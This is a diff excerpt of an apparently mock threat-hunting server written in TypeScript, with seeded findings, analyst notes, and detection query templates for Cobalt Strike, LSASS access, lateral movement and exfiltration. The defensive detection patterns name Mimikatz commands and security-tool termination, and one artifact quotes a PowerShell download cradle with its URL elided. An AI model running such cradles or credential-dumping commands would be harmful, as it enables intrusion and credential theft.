+   675→      { id: 'dq-015', name: 'AV Service Stop', query: "ServiceChange WHERE ServiceName In ('WinDefend', 'MsMpEng', 'cbservice', 'SentinelAgent') AND NewState='Stopped'", dataSource: 'Windows Events', language: 'KQL' },
+   676→      { id: 'dq-016', name: 'Security Tool Termination', query: "ProcessTermination WHERE TargetProcess In ('msmpeng.exe', 'cb.exe', 'sentinelagent.exe')", dataSource: 'EDR', language: 'KQL' }
+   677→    ],
+   678→    references: ['https://attack.mitre.org/techniques/T1562/001/']
+   679→  }
+   680→];
+   681→
+   682→const dataSources: DataSource[] = [
+   683→  {
+   684→    id: 'ds-001',
+   685→    name: 'Windows Security Event Log',
+   686→    type: 'windows_event',
+   687→    status: 'connected',
+   688→    connectionString: 'wevt://dc01.corp.local/Security',
+   689→    lastSync: '2025-01-15T14:58:00Z',
+   690→    recordCount: 15284739,
+   691→    capabilities: ['authentication', 'process_creation', 'registry_audit', 'object_access', 'policy_change'],
+   692→    retentionDays: 90
+   693→  },
+   694→  {
+   695→    id: 'ds-002',
+   696→    name: 'Sysmon (System Monitor)',
+   697→    type: 'sysmon',
+   698→    status: 'connected',
+   699→    connectionString: 'sysmon://collector.corp.local:514',
+   700→    lastSync: '2025-01-15T14:59:00Z',
+   701→    recordCount: 8934211,
+   702→    capabilities: ['process_creation', 'network_connection', 'registry_change', 'file_create', 'dns_query', 'image_load', 'process_access'],
+   703→    retentionDays: 60
+   704→  },
+   705→  {
+   706→    id: 'ds-003',
+   707→    name: 'CrowdStrike Falcon EDR',
+   708→    type: 'edr',
+   709→    status: 'connected',
+   710→    connectionString: 'falcon://api.crowdstrike.com',
+   711→    lastSync: '2025-01-15T14:57:00Z',
+   712→    recordCount: 24561893,
+   713→    capabilities: ['process_detection', 'disk_io', 'network_detection', 'user_activity', 'script_execution', 'custom_ioa'],
+   714→    retentionDays: 365
+   715→  },
+   716→  {
+   717→    id: 'ds-004',
+   718→    name: 'Zeek/Bro Network Logs',
+   719→    type: 'network',
+   720→    status: 'connected',
+   721→    connectionString: 'zeek://sensor-01.corp.local:5514',
+   722→    lastSync: '2025-01-15T14:56:00Z',
+   723→    recordCount: 67452891,
+   724→    capabilities: ['conn', 'dns', 'http', 'ssl', 'files', 'sip', 'dhcp', 'ntp'],
+   725→    retentionDays: 30
+   726→  },
+   727→  {
+   728→    id: 'ds-005',
+   729→    name: 'CoreDNS Resolver',
+   730→    type: 'dns',
+   731→    status: 'connected',
+   732→    connectionString: 'dns://dns01.corp.local:53',
+   733→    lastSync: '2025-01-15T14:59:00Z',
+   734→    recordCount: 34219876,
+   735→    capabilities: ['query_log', 'response_log', 'zone_transfer', 'cache_inspection'],
+   736→    retentionDays: 14
+   737→  },
+   738→  {
+   739→    id: 'ds-006',
+   740→    name: 'Squid Proxy Logs',
+   741→    type: 'proxy',
+   742→    status: 'error',
+   743→    connectionString: 'squid://proxy.corp.local:3128',
+   744→    lastSync: '2025-01-15T12:30:00Z',
+   745→    recordCount: 12845623,
+   746→    capabilities: ['http_access', 'ssl_bump', 'url_category', 'bandwidth'],
+   747→    retentionDays: 45
+   748→  },
+   749→  {
+   750→    id: 'ds-007',
+   751→    name: 'Azure AD Sign-in Logs',
+   752→    type: 'cloud',
+   753→    status: 'connected',
+   754→    connectionString: 'azure://graph.microsoft.com/v1.0/auditLogs',
+   755→    lastSync: '2025-01-15T14:55:00Z',
+   756→    recordCount: 4567891,
+   757→    capabilities: ['sign_in', 'audit', 'provisioning', 'risk_detection', 'mfa_events'],
+   758→    retentionDays: 180
+   759→  },
+   760→  {
+   761→    id: 'ds-008',
+   762→    name: 'Carbon Black Response',
+   763→    type: 'edr',
+   764→    status: 'configuring',
+   765→    connectionString: 'carbonblack://defense.confer.io',
+   766→    lastSync: null,
+   767→    recordCount: 0,
+   768→    capabilities: ['process', 'filemod', 'netconn', 'regmod', 'crossproc'],
+   769→    retentionDays: 180
+   770→  }
+   771→];
+   772→
+   773→const findings: Finding[] = [
+   774→  {
+   775→    id: 'find-001',
+   776→    huntId: 'hunt-001',
+   777→    title: 'Cobalt Strike Beacon Detected on WS-0142',
+   778→    description: 'Strong indicators of Cobalt Strike beacon activity detected on workstation WS-0142. Beacon interval approximately 60 seconds with high jitter pattern consistent with Malleable C2 profile.',
+   779→    severity: 'critical',
+   780→    category: 'Malware',
+   781→    status: 'investigating',
+   782→    indicators: ['ioc-001', 'ioc-004', 'ioc-005'],
+   783→    artifacts: [
+   784→      { type: 'process', value: 'update.exe', description: 'Beacon process masquerading as software updater' },
+   785→      { type: 'file', value: 'C:\\Users\\admin\\AppData\\Local\\Temp\\update.dat', description: 'Payload staging file' },
+   786→      { type: 'registry', value: 'HKCU\\Software\\Microsoft\\CurrentVersion\\Run\\UpdateService', description: 'Persistence mechanism' }
+   787→    ],
+   788→    evidence: [
+   789→      { type: 'log', path: '/evidence/hunt-001/sysmon_ws-0142.json', description: 'Sysmon process creation events' },
+   790→      { type: 'pcap', path: '/evidence/hunt-001/network_capture.pcap', description: 'Network traffic showing beacon pattern' }
+   791→    ],
+   792→    assignedTo: 'hunter-1',
+   793→    createdAt: '2025-01-15T08:15:00Z',
+   794→    updatedAt: '2025-01-15T14:30:00Z'
+   795→  },
+   796→  {
+   797→    id: 'find-002',
+   798→    huntId: 'hunt-001',
+   799→    title: 'Suspicious PowerShell Encoded Command',
+   800→    description: 'Detected encoded PowerShell command executed from Word document macro. Command downloads additional payload from known C2 infrastructure.',
+   801→    severity: 'high',
+   802→    category: 'Initial Access',
+   803→    status: 'confirmed',
+   804→    indicators: ['ioc-004'],
+   805→    artifacts: [
+   806→      { type: 'process', value: 'powershell.exe -enc XYZ...', description: 'Base64 encoded command' },
+   807→      { type: 'file', value: 'C:\\Users\\victim\\Downloads\\invoice.docx', description: 'Malicious document' }
+   808→    ],
+   809→    evidence: [
+   810→      { type: 'log', path: '/evidence/hunt-001/powershell_block.log', description: 'Script block logging capture' }
+   811→    ],
+   812→    assignedTo: 'hunter-2',
+   813→    createdAt: '2025-01-15T10:45:00Z',
+   814→    updatedAt: '2025-01-15T12:00:00Z'
+   815→  },
+   816→  {
+   817→    id: 'find-003',
+   818→    huntId: 'hunt-002',
+   819→    title: 'LSASS Memory Access by Unknown Process',
+   820→    description: 'Process "svchost.exe" (PID 4892) with incorrect parent attempted to open LSASS with PROCESS_VM_READ access. Process image hash does not match legitimate svchost.exe.',
+   821→    severity: 'critical',
+   822→    category: 'Credential Access',
+   823→    status: 'investigating',
+   824→    indicators: ['ioc-002'],
+   825→    artifacts: [
+   826→      { type: 'process', value: 'svchost.exe (fake)', description: 'Impersonated legitimate process' },
+   827→      { type: 'hash', value: 'a1b2c3d4e5f6... (SHA256)', description: 'Mismatched file hash' }
+   828→    ],
+   829→    evidence: [
+   830→      { type: 'log', path: '/evidence/hunt-002/sysmon_access.log', description: 'Sysmon Event ID 10 capture' },
+   831→      { type: 'memory_dump', path: '/evidence/hunt-002/svchost_fake.dmp', description: 'Memory dump of suspicious process' }
+   832→    ],
+   833→    assignedTo: 'hunter-1',
+   834→    createdAt: '2025-01-14T14:22:00Z',
+   835→    updatedAt: '2025-01-15T09:15:00Z'
+   836→  },
+   837→  {
+   838→    id: 'find-004',
+   839→    huntId: 'hunt-003',
+   840→    title: 'SMB Lateral Movement from Compromised Workstation',
+   841→    description: 'Multiple SMB connections to IPC$ share from workstation WS-0089 (previously flagged as compromised). Connections targeted domain controller and file servers.',
+   842→    severity: 'high',
+   843→    category: 'Lateral Movement',
+   844→    status: 'confirmed',
+   845→    indicators: ['ioc-006'],
+   846→    artifacts: [
+   847→      { type: 'connection', value: 'WS-0089 -> DC01 (TCP/445)', description: 'SMB session to domain controller' },
+   848→      { type: 'connection', value: 'WS-0089 -> FILESRV01 (TCP/445)', description: 'SMB session to file server' }
+   849→    ],
+   850→    evidence: [
+   851→      { type: 'log', path: '/evidence/hunt-003/smb_sessions.evtx', description: 'Windows Security event logs' },
+   852→      { type: 'pcap', path: '/evidence/hunt-003/smb_traffic.pcap', description: 'SMB protocol capture' }
+   853→    ],
+   854→    assignedTo: 'hunter-2',
+   855→    createdAt: '2025-01-13T16:30:00Z',
+   856→    updatedAt: '2025-01-14T11:00:00Z'
+   857→  },
+   858→  {
+   859→    id: 'find-005',
+   860→    huntId: 'hunt-004',
+   861→    title: 'Scheduled Task Persistence Discovered',
+   862→    description: 'Malicious scheduled task "GoogleUpdateService" created to maintain persistence. Executes PowerShell download cradle every 30 minutes.',
+   863→    severity: 'medium',
+   864→    category: 'Persistence',
+   865→    status: 'remediated',
+   866→    indicators: [],
+   867→    artifacts: [
+   868→      { type: 'scheduled_task', value: '\\Microsoft\\GoogleUpdateService', description: 'Malicious task name' },
+   869→      { type: 'command', value: 'powershell -c "IEX(New-Object Net.WebClient).DownloadString(...)"', description: 'Task action command' }
+   870→    ],
+   871→    evidence: [
+   872→      { type: 'log', path: '/evidence/hunt-004/task_creation.log', description: 'Event ID 4698 capture' },
+   873→      { type: 'registry', path: '/evidence/hunt-004/task_registry.reg', description: 'Scheduled Tasks registry export' }
+   874→    ],
+   875→    assignedTo: 'hunter-3',
+   876→    createdAt: '2025-01-11T09:15:00Z',
+   877→    updatedAt: '2025-01-12T17:00:00Z'
+   878→  }
+   879→];
+   880→
+   881→const bookmarks: Bookmark[] = [
+   882→  { id: 'bm-001', userId: 'hunter-1', itemType: 'indicator', itemId: 'ioc-001', note: 'Critical IOC - block at perimeter', createdAt: '2025-01-15T08:30:00Z' },
+   883→  { id: 'bm-002', userId: 'hunter-1', itemType: 'finding', itemId: 'find-001', note: 'Priority investigation - escalate if confirmed', createdAt: '2025-01-15T08:45:00Z' },
+   884→  { id: 'bm-003', userId: 'hunter-2', itemType: 'query', itemId: 'query-002', note: 'High-value query for credential hunts', createdAt: '2025-01-14T10:00:00Z' },
+   885→  { id: 'bm-004', userId: 'hunter-2', itemType: 'ttp', itemId: 'ttp-002', note: 'Key technique for current investigation', createdAt: '2025-01-14T10:15:00Z' },
+   886→  { id: 'bm-005', userId: 'hunter-3', itemType: 'hunt', itemId: 'hunt-004', note: 'Completed successfully - good template', createdAt: '2025-01-12T17:15:00Z' }
+   887→];
+   888→
+   889→const notes: Note[] = [
+   890→  {
+   891→    id: 'note-001',
+   892→    huntId: 'hunt-001',
+   893→    author: 'hunter-1',
+   894→    content: 'Initial investigation confirms beacon pattern. Sleep interval of ~60s with ±15% jitter matches CS default config. Next step: extract Malleable profile from PCAP.',
+   895→    createdAt: '2025-01-15T09:00:00Z',
+   896→    updatedAt: '2025-01-15T09:00:00Z',
+   897→    mentions: ['hunter-2'],
+   898→    attachments: []
+   899→  },
+   900→  {
+   901→    id: 'note-002',
+   902→    huntId: 'hunt-001',
+   903→    author: 'hunter-2',
+   904→    content: 'Completed malware sandbox analysis. Confirmed Cobalt Strike 4.7 with custom profile. YARA rule submitted to IOC database. @hunter-1 please review.',
+   905→    createdAt: '2025-01-15T11:30:00Z',
+   906→    updatedAt: '2025-01-15T11:30:00Z',
+   907→    mentions: ['hunter-1'],
+   908→    attachments: ['/reports/cs_analysis.pdf']
+   909→  },
+   910→  {
+   911→    id: 'note-003',
+   912→    huntId: 'hunt-002',
+   913→    author: 'hunter-1',
+   914→    content: 'Found correlation between LSASS access events and scheduled task creation on same host. Likely same actor using multiple techniques. Need to check for pass-the-hash evidence.',
+   915→    createdAt: '2025-01-14T15:00:00Z',
+   916→    updatedAt: '2025-01-14T15:00:00Z',
+   917→    mentions: [],
+   918→    attachments: []
+   919→  },
+   920→  {
+   921→    id: 'note-004',
+   922→    huntId: 'hunt-003',
+   923→    author: 'hunter-2',
+   924→    content: 'Lateral movement timeline reconstructed. Initial compromise was 72 hours ago. 12 unique hosts contacted via SMB. Recommend immediate isolation of affected systems.',
+   925→    createdAt: '2025-01-13T17:00:00Z',
+   926→    updatedAt: '2025-01-13T17:00:00Z',
+   927→    mentions: ['hunter-3', 'soc-team'],
+   928→    attachments: ['/evidence/lateral_movement_timeline.xlsx']
+   929→  }
+   930→];
+   931→
+   932→const templates: HuntTemplate[] = [
+   933→  {
+   934→    id: 'tmpl-001',
+   935→    name: 'Initial Compromise Detection',
+   936→    description: 'Hunt for initial access vectors including phishing, drive-by downloads, and supply chain attacks',
+   937→    category: 'Initial Access',
+   938→    hypothesis: 'An adversary has gained initial access to our environment through a common attack vector',
+   939→    queries: [
+   940→      { name: 'Phishing Document Detection', query: "EventID=1 WHERE ParentImage LIKE '%\\outlook.exe%' AND Image LIKE '%\\winword.exe%'", dataSource: 'Sysmon' },
+   941→      { name: 'Suspicious Downloads', query: "EventID=1 WHERE Image LIKE '%\\downloads\\%' AND (CommandLine Contains '.exe' OR CommandLine Contains '.zip')", dataSource: 'Sysmon' },
+   942→      { name: 'Macro Execution', query: "EventID=4104 WHERE ScriptBlockText Contains 'Shell' OR ScriptBlockText Contains 'WScript.Shell'", dataSource: 'Windows Events' }
+   943→    ],
+   944→    dataSources: ['Sysmon', 'EDR', 'Email Gateway'],
+   945→    estimatedDuration: '2-4 hours',
+   946→    difficulty: 'beginner',
+   947→    tags: ['phishing', 'initial-access', 'macro', 'download']
+   948→  },
+   949→  {
+   950→    id: 'tmpl-002',
+   951→    name: 'Cobalt Strike Hunter',
+   952→    description: 'Comprehensive hunt for Cobalt Strike beacon activity and team servers',
+   953→    category: 'C2 Detection',
+   954→    hypothesis: 'Cobalt Strike or similar C2 framework is being used for command and control',
+   955→    queries: [
+   956→      { name: 'Beacon Pattern Detection', query: "NetworkConnection WHERE Duration BETWEEN 50 AND 70 AND IntervalConsistency > 90%", dataSource: 'Network' },
+   957→      { name: 'CS Process Patterns', query: "ProcessCreation WHERE (ParentImage LIKE '%\\word.exe%' AND Image LIKE '%\\cmd.exe%') OR Image LIKE '%\\powershell.exe' AND CommandLine Contains '-enc'", dataSource: 'Sysmon' },
+   958→      { name: 'Malleable C2 Profile', query: "HTTPRequest WHERE (UserAgent Contains 'Mozilla/5.0' AND Path Contains '/api/') OR (Header Contains 'X-Requested-With')", dataSource: 'Proxy' }
+   959→    ],
+   960→    dataSources: ['Sysmon', 'Network', 'DNS', 'Proxy', 'EDR'],
+   961→    estimatedDuration: '4-8 hours',
+   962→    difficulty: 'intermediate',
+   963→    tags: ['cobalt-strike', 'beacon', 'c2', 'red-team']
+   964→  },
+   965→  {
+   966→    id: 'tmpl-003',
+   967→    name: 'Credential Harvesting Hunt',
+   968→    description: 'Detect credential theft techniques including LSASS dumping, keylogging, and token theft',
+   969→    category: 'Credential Access',
+   970→    hypothesis: 'Attackers are actively harvesting credentials to expand access',
+   971→    queries: [
+   972→      { name: 'LSASS Access', query: "EventID=10 WHERE TargetImage LIKE '%lsass.exe%' AND GrantedAccess Contains '0x1010'", dataSource: 'Sysmon' },
+   973→      { name: 'Mimikatz Signatures', query: "ProcessCreation WHERE (CommandLine Contains 'sekurlsa' OR CommandLine Contains 'kerberos::ptt' OR CommandLine Contains 'privilege::debug')", dataSource: 'EDR' },
+   974→      { name: 'Token Impersonation', query: "EventID=10 WHERE GrantedAccess Contains '0x0800' AND TargetProcess Contains 'lsass'", dataSource: 'Sysmon' }
+   975→    ],
+   976→    dataSources: ['Sysmon', 'EDR', 'Windows Events'],
+   977→    estimatedDuration: '3-6 hours',
+   978→    difficulty: 'intermediate',
+   979→    tags: ['credentials', 'mimikatz', 'lsass', 'token']
+   980→  },
+   981→  {
+   982→    id: 'tmpl-004',
+   983→    name: 'Lateral Movement Tracker',
+   984→    description: 'Track and detect lateral movement across the network using various protocols',
+   985→    category: 'Lateral Movement',
+   986→    hypothesis: 'An adversary is moving laterally after initial compromise',
+   987→    queries: [
+   988→      { name: 'SMB Lateral Movement', query: "EventID=5145 WHERE ShareName LIKE '\\\\*\\IPC$' AND RelativeTargetName IN ('svcctl', 'winreg')", dataSource: 'Windows Events' },
+   989→      { name: 'RDP Connections', query: "EventID=4624 WHERE LogonType=10 AND AuthenticationPackage='Negotiate' AND NOT ComputerName=Workstation", dataSource: 'Windows Events' },
+   990→      { name: 'PSExec Execution', query: "ProcessCreation WHERE CommandLine Contains 'PSEXEC' OR CommandLine Contains 'Admin$'", dataSource: 'Sysmon' },
+   991→      { name: 'WMIC Remote', query: "ProcessCreation WHERE Image='wmic.exe' AND CommandLine Contains '/node:'", dataSource: 'Sysmon' }
+   992→    ],
+   993→    dataSources: ['Windows Events', 'Sysmon', 'Network', 'EDR'],
+   994→    estimatedDuration: '4-6 hours',
+   995→    difficulty: 'advanced',
+   996→    tags: ['lateral-movement', 'smb', 'rdp', 'wmic', 'psexec']
+   997→  },
+   998→  {
+   999→    id: 'tmpl-005',
+  1000→    name: 'Persistence Mechanism Sweep',
+  1001→    description: 'Comprehensive sweep for persistence mechanisms across all common locations',
+  1002→    category: 'Persistence',
+  1003→    hypothesis: 'Attackers have established persistence to maintain access after initial compromise',
+  1004→    queries: [
+  1005→      { name: 'Run Keys', query: "EventID=4657 WHERE ObjectName LIKE '%\\CurrentVersion\\Run%'", dataSource: 'Windows Events' },
+  1006→      { name: 'Scheduled Tasks', query: "EventID=4698 WHERE TaskName NOT LIKE '%\\Microsoft\\%'", dataSource: 'Windows Events' },
+  1007→      { name: 'Service Installation', query: "EventID=7045 WHERE ImagePath NOT LIKE '%\\Windows\\%'", dataSource: 'Windows Events' },
+  1008→      { name: 'WMI Event Subscription', query: "EventID=5861 OR EventID=19 OR EventID=21", dataSource: 'WMI' },
+  1009→      { name: 'DLL Search Order Hijacking', query: "FileCreation WHERE TargetFilename LIKE '%\\Program Files\\%.dll' AND NOT Signed=True", dataSource: 'Sysmon' }
+  1010→    ],
+  1011→    dataSources: ['Windows Events', 'Sysmon', 'WMI', 'EDR'],
+  1012→    estimatedDuration: '6-10 hours',
+  1013→    difficulty: 'advanced',
+  1014→    tags: ['persistence', 'registry', 'services', 'wmi', 'scheduled-tasks']
+  1015→  },
+  1016→  {
+  1017→    id: 'tmpl-006',
+  1018→    name: 'Data Exfiltration Detector',
+  1019→    description: 'Detect data exfiltration attempts through various channels',
+  1020→    category: 'Exfiltration',
+  1021→    hypothesis: 'Sensitive data is being or has been exfiltrated from the environment',
+  1022→    queries: [
+  1023→      { name: 'Large Uploads', query: "NetworkConnection WHERE Direction='Outbound' AND BytesSent>10485760 AND Port In (80, 443)", dataSource: 'Network' },
+  1024→      { name: 'DNS Tunneling', query: "DnsQuery WHERE QueryLength>50 AND Entropy>4.5 GROUP BY SourceIP HAVING COUNT>100", dataSource: 'DNS' },
+  1025→      { name: 'Cloud Storage Access', query: "HTTPRequest WHERE Host In ('dropbox.com', 'drive.google.com', 'onedrive.com') AND BytesSent>5242880", dataSource: 'Proxy' },
+  1026→      { name: 'USB File Copy', query: "EventID=3 WHERE Image Like '%\\explorer.exe%' AND TargetFilename LIKE '%:\\*'", dataSource: 'Sysmon' }
+  1027→    ],
+  1028→    dataSources: ['Network', 'DNS', 'Proxy', 'DLP', 'Sysmon'],
+  1029→    estimatedDuration: '4-8 hours',
+  1030→    difficulty: 'expert',
+  1031→    tags: ['exfiltration', 'dns-tunneling', 'cloud', 'usb', 'data-loss']
+  1032→  }
+  1033→];
+  1034→
+  1035→// ===== UTILITY FUNCTIONS =====
+  1036→
+  1037→function generateId(prefix: string): string {
+  1038→  return `${prefix}-${Date.now().toString(36)}-${Math.random().toString(36).substr(2, 9)}`;
+  1039→}
+  1040→
+  1041→function jsonResponse(data: unknown, status = 200) {
+  1042→  return new Response(JSON.stringify(data), {
+  1043→    status,
+  1044→    headers: { 'Content-Type': 'application/json' }
+  1045→  });
+  1046→}
+  1047→
+  1048→function errorResponse(message: string, status = 400) {
+  1049→  return jsonResponse({ error: message }, status);
+  1050→}
+  1051→
+  1052→// ===== SERVER SETUP =====
+  1053→
+  1054→const server = Bun.serve({
+  1055→  port: PORT,
+  1056→  async fetch(req: Request) {
+  1057→    const url = new URL(req.url);
+  1058→    const path = url.pathname;
+  1059→    const method = req.method;
+  1060→
+  1061→    // CORS headers
+  1062→    const corsHeaders = {
+  1063→      'Access-Control-Allow-Origin': '*',
+  1064→      'Access-Control-Allow-Methods': 'GET, POST, PUT, DELETE, OPTIONS',
+  1065→      'Access-Control-Allow-Headers': 'Content-Type, Authorization'
+  1066→    };
+  1067→
+  1068→    if (method === 'OPTIONS') {
+  1069→      return new Response(null, { headers: corsHeaders });
+  1070→    }
+  1071→
+  1072→    try {
+  1073→      // ===== ROOT ENDPOINT =====
+  1074→      if (path === '/' && method === 'GET') {
+  1075→        return jsonResponse({
+  1076→          service: 'Threat Hunting Workbench',
+  1077→          version: '1.0.0',
+  1078→          description: 'Proactive threat hunting and hypothesis-driven investigation platform',
+  1079→          endpoints: {
+  1080→            health: '/api/health',
+  1081→            hunts: '/api/hunts',
+  1082→            hypotheses: '/api/hypotheses',
+  1083→            queries: '/api/queries',
+  1084→            indicators: '/api/indicators',
+  1085→            ttps: '/api/ttps',
+  1086→            dataSources: '/api/data-sources',
+  1087→            findings: '/api/findings',
+  1088→            reports: '/api/reports',
+  1089→            analytics: '/api/analytics',
+  1090→            bookmarks: '/api/bookmarks',
+  1091→            collaboration: '/api/collaboration',
+  1092→            templates: '/api/templates'
+  1093→          },
+  1094→          documentation: 'See README.md for complete API reference'
+  1095→        }, 200, corsHeaders);
+  1096→      }
+  1097→
+  1098→      // ===== HEALTH CHECK =====
+  1099→      if (path === '/api/health' && method === 'GET') {
+  1100→        return jsonResponse({
+  1101→          status: 'healthy',
+  1102→          timestamp: new Date().toISOString(),
+  1103→          uptime: process.uptime(),
+  1104→          version: '1.0.0',
+  1105→          statistics: {
+  1106→            totalHunts: hunts.length,
+  1107→            activeHunts: hunts.filter(h => h.status === 'active').length,
+  1108→            totalIndicators: indicators.length,
+  1109→            totalFindings: findings.length,
+  1110→            totalQueries: savedQueries.length,
+  1111→            connectedDataSources: dataSources.filter(d => d.status === 'connected').length
+  1112→          }
+  1113→        }, 200, corsHeaders);
+  1114→      }
+  1115→
+  1116→      // ===== HUNTS API =====
+  1117→      
+  1118→      // List all hunts
+  1119→      if (path === '/api/hunts' && method === 'GET') {
+  1120→        const statusFilter = url.searchParams.get('status');
+  1121→        let filteredHunts = [...hunts];
+  1122→        
+  1123→        if (statusFilter) {
+  1124→          filteredHunts = filteredHunts.filter(h => h.status === statusFilter);
+  1125→        }
+  1126→
+  1127→        return jsonResponse({
+  1128→          hunts: filteredHunts,
+  1129→          total: filteredHunts.length,
+  1130→          summary: {
+  1131→            byStatus: {
+  1132→              planning: hunts.filter(h => h.status === 'planning').length,
+  1133→              active: hunts.filter(h => h.status === 'active').length,
+  1134→              paused: hunts.filter(h => h.status === 'paused').length,
+  1135→              completed: hunts.filter(h => h.status === 'completed').length,
+  1136→              cancelled: hunts.filter(h => h.status === 'cancelled').length
+  1137→            },
+  1138→            byPriority: {
+  1139→              critical: hunts.filter(h => h.priority === 'critical').length,
+  1140→              high: hunts.filter(h => h.priority === 'high').length,
+  1141→              medium: hunts.filter(h => h.priority === 'medium').length,
+  1142→              low: hunts.filter(h => h.priority === 'low').length
+  1143→            }
+  1144→          }
+  1145→        }, 200, corsHeaders);
+  1146→      }
+  1147→
+  1148→      // Create new hunt
+  1149→      if (path === '/api/hunts/create' && method === 'POST') {
+  1150→        const body = await req.json();
+  1151→        const newHunt: Hunt = {
+  1152→          id: generateId('hunt'),
+  1153→          name: body.name || 'Untitled Hunt',
+  1154→          description: body.description || '',
+  1155→          status: body.status || 'planning',
+  1156→          priority: body.priority || 'medium',
+  1157→          hypothesisId: body.hypothesisId,
+  1158→          assignedTo: body.assignedTo || [],
+  1159→          createdAt: new Date().toISOString(),
+  1160→          updatedAt: new Date().toISOString(),
+  1161→          findings: 0,
+  1162→          indicators: 0,
+  1163→          queriesExecuted: 0,
+  1164→          tags: body.tags || []
+  1165→        };
+  1166→        hunts.push(newHunt);
+  1167→        return jsonResponse({ hunt: newHunt, message: 'Hunt created successfully' }, 201, corsHeaders);
+  1168→      }
+  1169→
+  1170→      // Get hunt details
+  1171→      const huntDetailMatch = path.match(/^\/api\/hunts\/([^/]+)$/);
+  1172→      if (huntDetailMatch && method === 'GET') {
+  1173→        const huntId = huntDetailMatch[1];
+  1174→        const hunt = hunts.find(h => h.id === huntId);
+  1175→        
+  1176→        if (!hunt) {
+  1177→          return errorResponse('Hunt not found', 404);
+  1178→        }
+  1179→
+  1180→        const huntFindings = findings.filter(f => f.huntId === huntId);
+  1181→        const huntIndicators = indicators.filter(i => i.sourceHunt === huntId);
+  1182→        const huntNotes = notes.filter(n => n.huntId === huntId);
+  1183→
+  1184→        return jsonResponse({
+  1185→          ...hunt,
+  1186→          findings: huntFindings,
+  1187→          indicators: huntIndicators,
+  1188→          notes: huntNotes,
+  1189→          hypothesis: hunt.hypothesisId ? hypotheses.find(h => h.id === hunt.hypothesisId) : null
+  1190→        }, 200, corsHeaders);
+  1191→      }
+  1192→
+  1193→      // Update hunt
+  1194→      const huntUpdateMatch = path.match(/^\/api\/hunts\/([^/]+)\/update$/);
+  1195→      if (huntUpdateMatch && method === 'PUT') {
+  1196→        const huntId = huntUpdateMatch[1];
+  1197→        const huntIndex = hunts.findIndex(h => h.id === huntId);
+  1198→        
+  1199→        if (huntIndex === -1) {
+  1200→          return errorResponse('Hunt not found', 404);
+  1201→        }
+  1202→
+  1203→        const body = await req.json();
+  1204→        hunts[huntIndex] = {
+  1205→          ...hunts[huntIndex],
+  1206→          ...body,
+  1207→          updatedAt: new Date().toISOString()
+  1208→        };
+  1209→
+  1210→        return jsonResponse({ hunt: hunts[huntIndex], message: 'Hunt updated successfully' }, 200, corsHeaders);
+  1211→      }
+  1212→
+  1213→      // Complete hunt
+  1214→      const huntCompleteMatch = path.match(/^\/api\/hunts\/([^/]+)\/complete$/);
+  1215→      if (huntCompleteMatch && method === 'POST') {
+  1216→        const huntId = huntCompleteMatch[1];
+  1217→        const huntIndex = hunts.findIndex(h => h.id === huntId);
+  1218→        
+  1219→        if (huntIndex === -1) {
+  1220→          return errorResponse('Hunt not found', 404);
+  1221→        }
+  1222→
+  1223→        hunts[huntIndex].status = 'completed';
+  1224→        hunts[huntIndex].completedAt = new Date().toISOString();
+  1225→        hunts[huntIndex].updatedAt = new Date().toISOString();
+  1226→
+  1227→        return jsonResponse({ hunt: hunts[huntIndex], message: 'Hunt marked as completed' }, 200, corsHeaders);
+  1228→      }
+  1229→
+  1230→      // ===== HYPOTHESES API =====
+  1231→
+  1232→      // Get hypothesis library
+  1233→      if (path === '/api/hypotheses' && method === 'GET') {
+  1234→        const statusFilter = url.searchParams.get('status');
+  1235→        let filteredHypotheses = [...hypotheses];
+  1236→        
+  1237→        if (statusFilter) {
+  1238→          filteredHypotheses = filteredHypotheses.filter(h => h.status === statusFilter);
+  1239→        }
+  1240→
+  1241→        return jsonResponse({
+  1242→          hypotheses: filteredHypotheses,
+  1243→          total: filteredHypotheses.length,
+  1244→          tactics: [...new Set(hypotheses.map(h => h.mitreTactic))],
+  1245→          summary: {
+  1246→            byStatus: {
+  1247→              draft: hypotheses.filter(h => h.status === 'draft').length,
+  1248→              testing: hypotheses.filter(h => h.status === 'testing').length,
+  1249→              validated: hypotheses.filter(h => h.status === 'validated').length,
+  1250→              invalidated: hypotheses.filter(h => h.status === 'invalidated').length,
+  1251→              inconclusive: hypotheses.filter(h => h.status === 'inconclusive').length
+  1252→            },
+  1253→            averageConfidence: Math.round(hypotheses.reduce((sum, h) => sum + h.confidence, 0) / hypotheses.length)
+  1254→          }
+  1255→        }, 200, corsHeaders);
+  1256→      }
+  1257→
+  1258→      // Create hypothesis
+  1259→      if (path === '/api/hypotheses/create' && method === 'POST') {
+  1260→        const body = await req.json();
+  1261→        const newHypothesis: Hypothesis = {
+  1262→          id: generateId('hyp'),
+  1263→          title: body.title || 'Untitled Hypothesis',
+  1264→          description: body.description || '',
+  1265→          mitreTactic: body.mitreTactic || 'Unknown',
+  1266→          mitreTechnique: body.mitreTechnique,
+  1267→          techniqueId: body.techniqueId,
+  1268→          status: 'draft',
+  1269→          confidence: body.confidence || 50,
+  1270→          dataSources: body.dataSources || [],
+  1271→          queries: [],
+  1272→          createdAt: new Date().toISOString(),
+  1273→          updatedAt: new Date().toISOString(),
+  1274→          author: body.author || 'anonymous'
+  1275→        };
+  1276→        hypotheses.push(newHypothesis);
+  1277→        return jsonResponse({ hypothesis: newHypothesis, message: 'Hypothesis created successfully' }, 201, corsHeaders);
+  1278→      }
+  1279→
+  1280→      // ===== QUERIES API =====
+  1281→
+  1282→      // Get saved queries
+  1283→      if (path === '/api/queries' && method === 'GET') {
+  1284→        const category = url.searchParams.get('category');
+  1285→        const dataSource = url.searchParams.get('dataSource');
+  1286→        let filteredQueries = [...savedQueries];
+  1287→        
+  1288→        if (category) {
+  1289→          filteredQueries = filteredQueries.filter(q => q.category === category);
+  1290→        }
+  1291→        if (dataSource) {
+  1292→          filteredQueries = filteredQueries.filter(q => q.dataSource === dataSource);
+  1293→        }
+  1294→
+  1295→        return jsonResponse({
+  1296→          queries: filteredQueries,
+  1297→          total: filteredQueries.length,
+  1298→          categories: [...new Set(savedQueries.map(q => q.category))],
+  1299→          dataSources: [...new Set(savedQueries.map(q => q.dataSource))]
+  1300→        }, 200, corsHeaders);
+  1301→      }
+  1302→
+  1303→      // Save query
+  1304→      if (path === '/api/queries/save' && method === 'POST') {
+  1305→        const body = await req.json();
+  1306→        const newQuery: SavedQuery = {
+  1307→          id: generateId('query'),
+  1308→          name: body.name || 'Untitled Query',
+  1309→          description: body.description || '',
+  1310→          query: body.query || '',
+  1311→          dataSource: body.dataSource || 'General',
+  1312→          category: body.category || 'General',
+  1313→          tags: body.tags || [],
+  1314→          isPublic: body.isPublic ?? true,
